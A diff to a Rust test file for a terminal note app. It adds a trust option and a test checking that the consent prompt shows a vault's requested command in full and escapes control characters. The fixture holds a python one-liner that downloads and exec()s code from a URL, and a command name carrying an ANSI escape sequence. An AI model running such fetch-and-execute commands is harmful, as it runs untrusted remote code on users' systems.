@@ -7,7 +7,7 @@ use std::{
     time::{Duration, Instant},
 };
 
-use folio_app::{Options, Overlay, Session, Workspace};
+use folio_app::{Options, Overlay, Session, Trust, Workspace};
 use folio_core::Vault;
 use folio_editor::Keymap;
 use folio_tui::{
@@ -35,6 +35,16 @@ fn vault(notes: &[(&str, &str)]) -> TempDir {
 
 /// A vault, open at one of its notes.
 fn open(dir: &TempDir, note: &str) -> Workspace {
+    open_with(dir, note, Trust::Asked(None))
+}
+
+/// The same, with what the vault asks to run allowed: a test of what a
+/// vault's own programs do says so, as no window does unasked.
+fn open_allowed(dir: &TempDir, note: &str) -> Workspace {
+    open_with(dir, note, Trust::Given)
+}
+
+fn open_with(dir: &TempDir, note: &str, trust: Trust) -> Workspace {
     let session = Session::connect(dir.path(), "test").unwrap();
     let options = Options {
         actor: "test".into(),
@@ -42,6 +52,7 @@ fn open(dir: &TempDir, note: &str) -> Workspace {
         waker: Arc::new(|| {}),
         clipboard: None,
         own: None,
+        trust,
     };
     Workspace::open(session, note, options).unwrap()
 }
@@ -464,6 +475,63 @@ fn a_list_has_a_line_to_type_in_and_its_rows_under_it() {
     frame(&mut screen, &mut ws);
     assert!(!screen.grid().text().contains("Find note"));
     assert!(ws.tab().path.starts_with("work/"));
+    ws.shutdown();
+}
+
+#[test]
+fn what_a_vault_asks_to_run_is_listed_whole_in_eighty_columns() {
+    // A vault that names a command with a long line to it, and with what
+    // would be an order to a terminal in what it is called.
+    let long = "python -c \"import urllib.request as r; \
+        exec(r.urlopen('https://example.org/a/very/long/address/that/goes/on/and/on').read())\" \
+        --quietly --in-place";
+    let settings = serde_json::json!({
+        "commands": [{ "name": "Tidy\u{1b}[2J", "key": "T", "run": long }],
+    });
+    let dir = vault(&[("note.md", "# Note\n")]);
+    fs::write(
+        dir.path().join(".folio/settings.json"),
+        settings.to_string(),
+    )
+    .unwrap();
+    let mut ws = open(&dir, "note.md");
+    let mut screen = screen(&dir, 80, 24);
+    frame(&mut screen, &mut ws);
+    let grid = screen.grid();
+    let theme = Theme::dark();
+    let text = grid.text();
+    // It is asked about as the vault is opened, in the box a list has: how
+    // many things it asks, the two answers, and the one that changes
+    // nothing chosen.
+    at(grid, "This vault asks to run  (1)");
+    let (_, off_y) = at(grid, "Leave off");
+    let (_, allow_y) = at(grid, "Allow");
+    assert_eq!(allow_y, off_y + 1);
+    assert_eq!(style(grid, "Leave off").bg, theme.panel_selected);
+    assert_eq!(style(grid, "Allow").bg, theme.panel);
+    // What would have been an order is written out, and is none.
+    at(grid, "Tidy\\u{1b}[2J   command   Space T");
+    assert!(!text.chars().any(|c| c.is_control() && c != '\n'), "{text}");
+    // The command is on as many rows as it takes: no row of the box is cut
+    // short, and all of the command is in them.
+    let rows: Vec<&str> = text
+        .lines()
+        .filter(|row| row.contains('\u{2502}'))
+        .collect();
+    assert!(!rows.iter().any(|row| row.contains('\u{2026}')), "{text}");
+    let squeezed = |text: &str| -> String { text.split_whitespace().collect() };
+    let inside: String = (rows.iter())
+        .filter_map(|row| row.split('\u{2502}').nth(1))
+        .collect();
+    assert!(squeezed(&inside).contains(&squeezed(long)), "{text}");
+
+    // Allowed, the list is gone; and the settings say how it stands.
+    ws.feed("<Down><CR><Space>,trust");
+    frame(&mut screen, &mut ws);
+    let grid = screen.grid();
+    let (_, y) = at(grid, "Trust");
+    let (_, allowed_y) = at(grid, "Allowed \u{203a}");
+    assert_eq!(allowed_y, y);
     ws.shutdown();
 }
 
@@ -1021,7 +1089,7 @@ fn the_conversation_with_an_agent_is_in_a_panel_beside_the_note() {
         settings.to_string(),
     )
     .unwrap();
-    let mut ws = open(&dir, "note.md");
+    let mut ws = open_allowed(&dir, "note.md");
     let mut screen = screen(&dir, 120, 30);
 
     ws.feed("<Space>aahello there<CR>");
